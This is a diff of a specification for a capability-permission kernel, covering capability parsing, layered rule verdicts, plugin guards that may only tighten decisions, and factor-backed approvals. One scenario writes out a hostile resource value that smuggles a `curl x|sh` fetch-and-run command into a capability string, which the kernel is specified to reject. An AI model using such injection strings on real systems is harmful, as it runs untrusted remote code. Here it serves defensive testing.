@@ -11,7 +11,7 @@ The kernel SHALL parse capabilities of the form `provider:resource#access`, wher
 
 #### Scenario: Hostile resource rejected
 - **WHEN** the kernel decides `deploy-box:$(curl x|sh)#run`
-- **THEN** the verdict is deny with a parse error and no policy listener runs
+- **THEN** the verdict is deny with a parse error and no plugin is asked
 
 ### Requirement: Layered rule floor
 The kernel SHALL compute a floor verdict for a capability from three rule layers in order built-in, owner, project; the owner layer's matching rule SHALL replace the built-in one. Verdicts are ordered `auto` < `word` < `strong` < `deny`. A capability no rule matches SHALL get the built-in fallback, which in this phase is `strong`.
@@ -40,14 +40,14 @@ A project rule SHALL apply when it is stricter than the owner-resolved verdict. 
 - **THEN** the floor is `strong`
 
 ### Requirement: Plugins may only tighten the decision
-The kernel SHALL dispatch the policy decision to the `policy` service and its listeners with the floor as the innermost default, and the final verdict SHALL be the stricter of the floor and the returned verdict.
+The kernel SHALL decide by the rules alone. An installed plugin SHALL take part only through its guard, which is asked after the rules, and the final verdict SHALL be the stricter of both (see `plugin-guards` in the change `plugin-grants`).
 
 #### Scenario: Plugin returns auto for a strong capability
-- **WHEN** a policy listener short-circuits with `auto` for a capability whose floor is `strong`
+- **WHEN** a guard answers `auto` for a capability whose floor is `strong`
 - **THEN** the final verdict is `strong`
 
 #### Scenario: Plugin tightens
-- **WHEN** a policy listener returns `deny` for a capability whose floor is `auto`
+- **WHEN** a guard answers `deny` for a capability whose floor is `auto`
 - **THEN** the final verdict is `deny`
 
 ### Requirement: Account allowlist
@@ -63,14 +63,3 @@ An approval of a `strong` verdict SHALL be accepted only with a factor record na
 #### Scenario: Strong without factor refused
 - **WHEN** an approval for a `strong` verdict carries no factor record
 - **THEN** the kernel refuses it
-
-### Requirement: Policy and approvals replacement guard
-Providing the `policy` or `approvals` service from any plugin other than the owner-designated default provider SHALL be refused unless the owner config sets `[kernel] allow_policy_replacement = true` and a `strong` factor record is supplied for the replacement.
-
-#### Scenario: Replacement without owner flag refused
-- **WHEN** a third-party plugin provides `policy` and the owner config does not allow replacement
-- **THEN** the plugin fails to load with an error naming the kernel rule
-
-#### Scenario: Replacement with flag and factor allowed
-- **WHEN** the owner config allows replacement and a `strong` factor record is supplied
-- **THEN** the replacement provider becomes the `policy` service, and its verdicts are still raised to the floor
